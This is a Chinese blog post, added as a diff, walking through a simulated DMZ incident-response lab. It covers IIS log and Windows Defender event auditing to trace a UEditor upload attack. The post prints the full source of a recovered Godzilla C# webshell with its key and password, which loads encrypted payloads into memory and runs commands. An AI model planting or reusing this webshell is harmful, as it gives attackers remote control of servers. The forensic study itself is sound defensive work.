@@ -1,0 +1,488 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="dark"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>仿真DMZ环境应急响应靶场复盘 | juesdo's Blog</title><meta name="author" content="juesdo"><meta name="copyright" content="juesdo"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#0d0d0d"><meta name="description" content="qsnctf 仿真 DMZ 环境应急响应靶场全记录，涵盖 Windows Server 2019（DMZ1）日志审计、UEditor 上传漏洞溯源、哥斯拉木马识别，以及内网 Ubuntu（DMZ2）的 Nacos 后门排查与权限维持清理。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="仿真DMZ环境应急响应靶场复盘">
+<meta property="og:url" content="https://juesdo.github.io/2026/12/11/%E4%BB%BF%E7%9C%9FDMZ%E7%8E%AF%E5%A2%83%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/index.html">
+<meta property="og:site_name" content="juesdo&#39;s Blog">
+<meta property="og:description" content="qsnctf 仿真 DMZ 环境应急响应靶场全记录，涵盖 Windows Server 2019（DMZ1）日志审计、UEditor 上传漏洞溯源、哥斯拉木马识别，以及内网 Ubuntu（DMZ2）的 Nacos 后门排查与权限维持清理。">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://q1.qlogo.cn/g?b=qq&nk=1336359778&s=640">
+<meta property="article:published_time" content="2026-12-11T15:50:00.000Z">
+<meta property="article:modified_time" content="2026-12-11T15:43:39.708Z">
+<meta property="article:author" content="juesdo">
+<meta property="article:tag" content="Web安全">
+<meta property="article:tag" content="应急响应">
+<meta property="article:tag" content="靶场复现">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://q1.qlogo.cn/g?b=qq&nk=1336359778&s=640"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "仿真DMZ环境应急响应靶场复盘",
+  "url": "https://juesdo.github.io/2026/12/11/%E4%BB%BF%E7%9C%9FDMZ%E7%8E%AF%E5%A2%83%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/",
+  "image": "https://q1.qlogo.cn/g?b=qq&nk=1336359778&s=640",
+  "datePublished": "2026-12-11T15:50:00.000Z",
+  "dateModified": "2026-12-11T15:43:39.708Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "juesdo",
+      "url": "https://juesdo.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="https://q1.qlogo.cn/g?b=qq&nk=1336359778&s=100"><link rel="canonical" href="https://juesdo.github.io/2026/12/11/%E4%BB%BF%E7%9C%9FDMZ%E7%8E%AF%E5%A2%83%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/ui@6.1.14/dist/fancybox/fancybox.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
+
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
+
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'fancybox',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '仿真DMZ环境应急响应靶场复盘',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;600&display=swap"><link rel="stylesheet" href="/css/custom.css?v=2.8.0"><meta name="referrer" content="no-referrer" /><meta name="generator" content="Hexo 7.3.0"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="https://q1.qlogo.cn/g?b=qq&amp;nk=1336359778&amp;s=640" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">4</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">6</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">2</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/bg/wallhaven-zpz1ow.jpg);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">juesdo's Blog</span></a><a class="nav-page-title" href="/"><span class="site-name">仿真DMZ环境应急响应靶场复盘</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">仿真DMZ环境应急响应靶场复盘</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-11T15:50:00.000Z" title="发表于 2026-12-11 23:50:00">2026-12-11</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-11T15:43:39.708Z" title="更新于 2026-12-11 23:43:39">2026-12-11</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/">安全研究</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2 id="0x01-前言"><a href="#0x01-前言" class="headerlink" title="0x01 前言"></a>0x01 前言</h2><p>这个靶场我是在qsnctf上看到的，觉得能学到不少东西就写了这篇文章。既然这是前言部分，那么我就先讲一下什么是DMZ再开始打靶场。</p>
+<hr>
+<p>DMZ（Demilitarized Zone，隔离区或非军事化区）是部署在外部不可信网络（如互联网）与内部受信任局域网（内网）之间的物理或逻辑子网，用于安全地承载对外提供服务的系统，同时阻断外部流量直接触达核心内网。</p>
+<p>如下图所示的双防火墙架构中，流量从左侧的 <strong>Internet</strong> 进入，先经过 <strong>Perimeter Firewall</strong>（边界防火墙）过滤后进入中间的 **Demilitarized Zone (DMZ)**；而右侧的 <strong>Trusted Intranet</strong>（受信任内网）则由 <strong>Internal Firewall</strong>（内部防火墙）和 <strong>IDS</strong>（入侵检测系统）进一步隔离保护。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/jpeg/57560915/1796396615883-799e2cc3-904a-4b77-b3db-31ebf08647da.jpeg"></p>
+<p><strong>那说了这么多，为什么要这个DMZ呢？直接使用防火墙把内网和外网分开不行吗？</strong></p>
+<p>如果一个网络<strong>只访问外部资源、不对外提供任何业务</strong>（比如家庭宽带或纯客户端办公网），只用一台防火墙把内网和外网分开确实足够。但只要企业需要<strong>向互联网提供公开服务</strong>（如官网、对外 API、邮件服务器、VPN 网关），单纯的“内网 + 外网”二元架构就会陷入一个无解的矛盾：</p>
+<ol>
+<li><strong>彻底封死入站流量：</strong> 防火墙拒绝所有外网主动发起的连接。内网安全了，但外部用户也无法访问你的任何业务，对外服务无法运行。</li>
+<li><strong>在防火墙上“打洞”放行到内网：</strong> 为了让外网访问 Web 服务器，只能在防火墙上做端口映射（DNAT），把 <code>80/443</code> 端口直接指向内网里的某台服务器。<strong>这就是核心隐患的起点</strong>——此时这台 Web 服务器既暴露在公网上，又和员工办公机、财务系统、域控（AD）以及核心数据库处在同一个受信任内网（甚至同一个二层广播域）中。</li>
+</ol>
+<p>对外提供服务的 Web 应用代码复杂、迭代频繁，往往最容易出现漏洞。在没有 DMZ 的直连架构下，只要攻击者利用一个 Web 漏洞拿下了这台服务器的权限，那么边界防火墙就形同虚设了，攻击者直接可以在内网中横向移动拿下其它主机。</p>
+<p>因此DMZ充当了一个缓冲带：即便黑客拿下了DMZ服务器，他依然被困在隔离区内，无法直接触及核心内网。</p>
+<h2 id="0x02-实战"><a href="#0x02-实战" class="headerlink" title="0x02 实战"></a>0x02 实战</h2><p>题目描述：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">仿真DMZ环境应急响应</span><br><span class="line">描述：</span><br><span class="line">本次环境取自于实际应用中dmz隔离，仿真模拟了(生产车间/测试车间)环境，其中Windows server 2019系统为主要突破点，此机器搭建了一个对外开放的论坛，以便于让员工、客户等能够及时看到企业动态</span><br><span class="line">由于企业对于网络安全疏忽，未对生产车间及其它区域服务器做物理隔离，导致攻击者以Windows server 2019系统(DMZ1)为突破口攻击成功，获取终端权限后，攻击者未收手，而是进行内网漏洞扫描，拿下另一台Ubuntu(DMZ2)的机器，并做了权限维持操作，请根据题目描述依次排查进行学习</span><br><span class="line">注意：这些攻击都是在无安全设备的情况下进行的，所以在实战中遇到需根据日志及可能存在的漏洞去判断、测试、复盘等条件总结</span><br><span class="line">注意：web日志与系统日志有时区差别，这也仿真了在实战中一些开放配置不当导致的溯源难度加大问题</span><br><span class="line">机器1：Windows server 2019(双网卡)，账号密码：administrator/Solarsec521</span><br><span class="line">机器2：Ubuntu(单网卡)，账号密码：root/Solarsec521</span><br></pre></td></tr></table></figure>
+
+<hr>
+<h3 id="任务1"><a href="#任务1" class="headerlink" title="任务1"></a>任务1</h3><blockquote>
+<p><strong>根据开放服务排查审计日志，提交攻击者利用漏洞传入webshell的url，提交示例：flag{&#x2F;flag&#x2F;abc&#x2F;kk&#x3D;abc}</strong></p>
+</blockquote>
+<p>按下 <code>Win + R</code>，输入 <code>inetmgr</code> 并回车，打开 <strong>IIS 管理器</strong>，可以看到只有一个默认站点。从左侧站点目录（<code>admin</code>、<code>aspx</code>、<code>bin</code>、<code>tools</code>、<code>upload</code> 等）可以看出这是一个 ASP.NET 站点：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796456077985-eabcc424-8ac2-4426-bbdd-8e65eb8c66d4.png"></p>
+<p>所以这个站点的日志文件存放在 <code>C:\inetpub\logs\LogFiles\W3SVC1</code>，进入后找后缀为<code>.log</code>的文件：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796456325534-44c0bfef-6a50-42d5-9309-a5ec3b72bae9.png"></p>
+<p>打开修改日期最新的文件，搜POST方法能看到上传的目录：<code>/plugins/ueditor/net/</code>。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796457163132-c5feafb0-d89d-4616-8421-b8ef94a5c08c.png"></p>
+<p>这个日志里看得我眼花，用D盾扫一下看看能不能找到危险等级高的<code>.aspx</code>文件，果真有：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796465240764-aed1b83d-a536-4023-b5f1-fd6809060b10.png"></p>
+<p>打开其路径发现了三个webshell：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796465291288-ef2552d4-b689-4346-b3bc-79f7f00c7642.png"></p>
+<p>木马位于 <code>...\Ueditor\net\upload\image\20251224\</code> 目录下，查资料知道这是百度富文本编辑器（UEditor .NET 版）上传图片后的默认存储目录。</p>
+<p>在 UEditor .NET 版中，前端所有的上传功能（传图片、传附件、抓取远程图片）都不会直接请求各自的页面，而是全部统一提交给 <code>/plugins/Ueditor/net/controller.ashx</code>，再由 URL 参数 <code>action=xxx</code> 决定调用哪个处理类。</p>
+<p>因此 <strong>flag{&#x2F;plugins&#x2F;Ueditor&#x2F;net&#x2F;controller.ashx?action&#x3D;catchimage}</strong></p>
+<h3 id="任务2"><a href="#任务2" class="headerlink" title="任务2"></a>任务2</h3><blockquote>
+<p><strong>提交Windows defender病毒和威胁防护中，拦截攻击者最早执行的命令，提交示例：flag{dir}</strong></p>
+</blockquote>
+<p>第一反应一般都是去看事件日志，Windows Defender 常见相关事件：</p>
+<table>
+<thead>
+<tr>
+<th><strong>Event ID</strong></th>
+<th><strong>含义</strong></th>
+<th><strong>应急用途</strong></th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1116</td>
+<td>检测到威胁</td>
+<td>最先看，确认发现了什么</td>
+</tr>
+<tr>
+<td>1117</td>
+<td>已处理威胁</td>
+<td>看是否隔离&#x2F;删除&#x2F;清理</td>
+</tr>
+<tr>
+<td>1118</td>
+<td>处理失败</td>
+<td>需要人工继续处理</td>
+</tr>
+<tr>
+<td>1119</td>
+<td>严重处理失败</td>
+<td>高危，说明清理严重失败</td>
+</tr>
+<tr>
+<td>1121</td>
+<td>ASR 阻止行为</td>
+<td>查攻击命令&#x2F;脚本被拦截</td>
+</tr>
+<tr>
+<td>1122</td>
+<td>ASR 审计行为</td>
+<td>命中但未阻止</td>
+</tr>
+<tr>
+<td>5000</td>
+<td>实时保护开启</td>
+<td>看防护恢复</td>
+</tr>
+<tr>
+<td>5001</td>
+<td>实时保护关闭</td>
+<td>重点排查是否被攻击者关闭</td>
+</tr>
+<tr>
+<td>5007</td>
+<td>Defender 配置变更</td>
+<td>查排除项&#x2F;策略篡改</td>
+</tr>
+</tbody></table>
+<p>在靶机上按下 <code>Win + R</code>，输入 <code>eventvwr.msc</code> 并回车。在左侧目录树中依次双击展开 <strong>应用程序和服务日志</strong> → <strong>Microsoft</strong> → <strong>Windows</strong> → <strong>Windows Defender</strong> → 点击 <strong>Operational</strong>，然后点击筛选当前日志，把事件ID写成1116进行筛选，可以看到最早拦截的命令是<code>whoami</code>，因此答案为 **flag{whoami}**。</p>
+<h3 id="任务3"><a href="#任务3" class="headerlink" title="任务3"></a>任务3</h3><blockquote>
+<p><strong>提交Windows defender病毒和威胁防护中，杀软隔离的第一个webshell文件，提交文件名，提交示例：flag{shell.php}</strong></p>
+</blockquote>
+<p>接着看刚刚跟1116相关的日志，往下看包含 <code>file:_</code> 的记录，这些是被Defender检测并隔离的恶意文件。然后确定第一条即可。时间是：2025&#x2F;12&#x2F;24 11:24:15。其实看任务1的<code>C:\inetpub\logs\LogFiles\W3SVC1</code>也能找到。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796481686920-2c650b81-76ee-4dcb-b7fe-2bb9a9db4cbc.png"></p>
+<p><strong>flag：flag{6390217215502412559088650.aspx}</strong></p>
+<h3 id="任务4"><a href="#任务4" class="headerlink" title="任务4"></a>任务4</h3><blockquote>
+<p><strong>审计web日志，攻击者在多次上传webshell后，最终远控使用的webshell文件是哪个，提交文件名，提交示例：flag{shell.php}</strong></p>
+</blockquote>
+<p>分析IIS日志文件 <code>u_ex251224.log</code>，需要找出攻击者最终用于远程控制的webshell。判断依据是：该文件被持续、频繁地POST访问，且返回状态码为200（执行成功）。如果人工去分析这些日志太费眼睛了，我还不会写shell脚本（我菜炸了），因此这里使用了一个日志分析工具：<br><a target="_blank" rel="noopener" href="https://github.com/vam876/FastWLAT/releases/tag/v1.1.0">https://github.com/vam876/FastWLAT/releases/tag/v1.1.0</a></p>
+<p>发现webshell<code>6390217325293187938071651.aspx</code>的POST方法访问的次数最多：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796483974099-77241738-2052-465b-b02f-e6c56016aef9.png"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796484074170-98747d02-cf49-47bf-be80-d4551169d86f.png"></p>
+<p><strong>flag：flag{6390217325293187938071651.aspx}</strong></p>
+<h3 id="任务5"><a href="#任务5" class="headerlink" title="任务5"></a>任务5</h3><blockquote>
+<p><strong>提交攻击者最终使用的webshell中key和pass，提交示例：flag{key&amp;pass}</strong></p>
+</blockquote>
+<p>那就直接去分析一下这个文件即可，根据任务 4 知道最终使用的 webshell 是6390217325293187938071651.aspx。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796484398507-07f5612a-ee9d-4972-a200-e7a8119a9898.png"></p>
+<figure class="highlight csharp"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br></pre></td><td class="code"><pre><span class="line">&lt;%@ Page Language=<span class="string">&quot;C#&quot;</span> %&gt;</span><br><span class="line">    &lt;%@ Import Namespace=<span class="string">&quot;System&quot;</span> %&gt;</span><br><span class="line">    &lt;%@ Import Namespace=<span class="string">&quot;System.IO&quot;</span> %&gt;</span><br><span class="line">    &lt;%@ Import Namespace=<span class="string">&quot;System.Text&quot;</span> %&gt;</span><br><span class="line">    &lt;%@ Import Namespace=<span class="string">&quot;System.Reflection&quot;</span> %&gt;</span><br><span class="line">    &lt;%@ Import Namespace=<span class="string">&quot;System.Security.Cryptography&quot;</span> %&gt;</span><br><span class="line">    &lt;%</span><br><span class="line">    <span class="keyword">try</span></span><br><span class="line">    &#123;</span><br><span class="line">        <span class="built_in">string</span> key = <span class="string">&quot;3c6e0b8a9c15224a&quot;</span>;</span><br><span class="line">        <span class="built_in">string</span> pass = <span class="string">&quot;solar&quot;</span>;</span><br><span class="line"></span><br><span class="line">        <span class="built_in">byte</span>[] keyBytes = Encoding.Default.GetBytes(key);</span><br><span class="line">        <span class="built_in">byte</span>[] hashBytes = <span class="keyword">new</span> MD5CryptoServiceProvider().ComputeHash(Encoding.Default.GetBytes(pass + key));</span><br><span class="line">        <span class="built_in">string</span> md5 = BitConverter.ToString(hashBytes).Replace(<span class="string">&quot;-&quot;</span>, <span class="string">&quot;&quot;</span>);</span><br><span class="line"></span><br><span class="line">        <span class="built_in">byte</span>[] data = Convert.FromBase64String(Context.Request[pass]);</span><br><span class="line">        <span class="keyword">using</span> (<span class="keyword">var</span> aes = <span class="keyword">new</span> RijndaelManaged())</span><br><span class="line">        &#123;</span><br><span class="line">            data = aes.CreateDecryptor(keyBytes, keyBytes).TransformFinalBlock(data, <span class="number">0</span>, data.Length);</span><br><span class="line">        &#125;</span><br><span class="line"></span><br><span class="line">        <span class="keyword">if</span> (Context.Application[<span class="string">&quot;payload&quot;</span>] == <span class="literal">null</span>)</span><br><span class="line">        &#123;</span><br><span class="line">            MethodInfo loadMethod = <span class="keyword">typeof</span>(Assembly).GetMethod(<span class="string">&quot;Load&quot;</span>, <span class="keyword">new</span> Type[] &#123; <span class="keyword">typeof</span>(<span class="built_in">byte</span>[]) &#125;);</span><br><span class="line">            Context.Application[<span class="string">&quot;payload&quot;</span>] = (Assembly)loadMethod.Invoke(<span class="literal">null</span>, <span class="keyword">new</span> <span class="built_in">object</span>[] &#123; data &#125;);</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">else</span></span><br><span class="line">        &#123;</span><br><span class="line">            <span class="keyword">using</span> (<span class="keyword">var</span> outStream = <span class="keyword">new</span> MemoryStream())</span><br><span class="line">            &#123;</span><br><span class="line">                Assembly payloadAssembly = (Assembly)Context.Application[<span class="string">&quot;payload&quot;</span>];</span><br><span class="line">                <span class="built_in">object</span> instance = payloadAssembly.CreateInstance(<span class="string">&quot;LY&quot;</span>);</span><br><span class="line">                instance.Equals(outStream);</span><br><span class="line">                instance.Equals(data);</span><br><span class="line">                instance.ToString();</span><br><span class="line"></span><br><span class="line">                <span class="built_in">byte</span>[] result = outStream.ToArray();</span><br><span class="line">                <span class="built_in">string</span> encryptedResult;</span><br><span class="line">                <span class="keyword">using</span> (<span class="keyword">var</span> aes = <span class="keyword">new</span> RijndaelManaged())</span><br><span class="line">                &#123;</span><br><span class="line">                    <span class="built_in">byte</span>[] encryptedBytes = aes.CreateEncryptor(keyBytes, keyBytes).TransformFinalBlock(result, <span class="number">0</span>, result.Length);</span><br><span class="line">                    encryptedResult = Convert.ToBase64String(encryptedBytes);</span><br><span class="line">                &#125;</span><br><span class="line"></span><br><span class="line">                Context.Response.Write(md5.Substring(<span class="number">0</span>, <span class="number">16</span>));</span><br><span class="line">                Context.Response.Write(encryptedResult);</span><br><span class="line">                Context.Response.Write(md5.Substring(<span class="number">16</span>));</span><br><span class="line">            &#125;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line"><span class="keyword">catch</span> (Exception)</span><br><span class="line">&#123;</span><br><span class="line">&#125;</span><br><span class="line">%&gt;</span><br></pre></td></tr></table></figure>
+
+<p>攻击者最终远控使用的是<strong>哥斯拉（Godzilla）C# Base64</strong> 木马，核心特征如下：</p>
+<ul>
+<li><strong>连接密码（<code>pass</code>）</strong>：<code>solar</code></li>
+<li><strong>通信密钥（<code>key</code>）</strong>：<code>3c6e0b8a9c15224a</code>（对应密钥字符串的 MD5 前 16 位）</li>
+<li><strong>执行逻辑</strong>：首次请求通过反射 <code>Assembly.Load</code> 将恶意 DLL 载入内存并缓存在 <code>Context.Application[&quot;payload&quot;]</code> 中；后续请求实例化其中的 <code>LY</code> 类，借用重写的 <code>Equals()</code> 传入输出流与加密参数，调用 <code>ToString()</code> 触发命令执行，最后用 AES（<code>RijndaelManaged</code>）加密回显并拼接 <code>pass + key</code> 的 MD5 前后各 16 位校验头尾返回。</li>
+</ul>
+<p>解密一下，发现 <code>3c6e0b8a9c15224a</code> 解密后的明文就是 key，所以答案就是 **flag{key&amp;solar}**。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796484859532-2d37e97e-1936-4e40-82c3-824ad75dcab0.png"></p>
+<h3 id="任务6"><a href="#任务6" class="headerlink" title="任务6"></a>任务6</h3><blockquote>
+<p><strong>审计系统日志，提交攻击者远控后关闭Windows defender的时间，可使用桌面\工具\FullEventLogView辅助审计，提交示例：flag{2025&#x2F;1&#x2F;1 12:01:01}</strong></p>
+</blockquote>
+<p>根据任务二中我们收集的事件 id 知道，筛选事件ID 5001（实时保护被禁用），都不需要工具的。</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796485216437-b410a56a-4f38-4915-b0fd-0a5008cab902.png"></p>
+<p><strong>flag：flag{2025&#x2F;12&#x2F;24 12:24:07}</strong></p>
+<h3 id="任务7"><a href="#任务7" class="headerlink" title="任务7"></a>任务7</h3><blockquote>
+<p><strong>审计系统日志，提交攻击者创建的用户名及远程登录IP及时间，提交示例：flag{user&amp;1.1.1.1&amp;2025&#x2F;1&#x2F;1 12:01:01}</strong></p>
+</blockquote>
+<p>在事件查看器左侧依次展开 <strong>应用程序和服务日志</strong> → <strong>Microsoft</strong> → <strong>Windows</strong> → <strong>TerminalServices-LocalSessionManager</strong> → <strong>Operational</strong>。在中间列表找到 <strong><code>2025/12/24</code></strong> 紧随账号创建之后的事件 ID **<code>21</code>**（远程桌面服务：会话登录成功）：</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/57560915/1796566072007-c9121455-b635-4c4f-8800-84ef46ea31e3.png"></p>
+<p><strong>flag{$system&amp;192.168.70.3&amp;2025&#x2F;12&#x2F;24 13:32:17}</strong></p>
+<h3 id="任务8"><a href="#任务8" class="headerlink" title="任务8"></a>任务8</h3><blockquote>
+<p><strong>攻击者为了进行内网渗透，上传了内网扫描工具及其它恶意文件，提交文件的所在路径，提交示例：flag{C:\Windows\System32}</strong></p>
+</blockquote>
+<p>攻击者在获取系统权限并创建后门账户后，通常会上传内网渗透工具进行横向移动。需要查找攻击时间段内新创建的可执行文件。</p>
+<p>使用PowerShell查找攻击发生后（2025年12月24日）新创建的exe文件：</p>
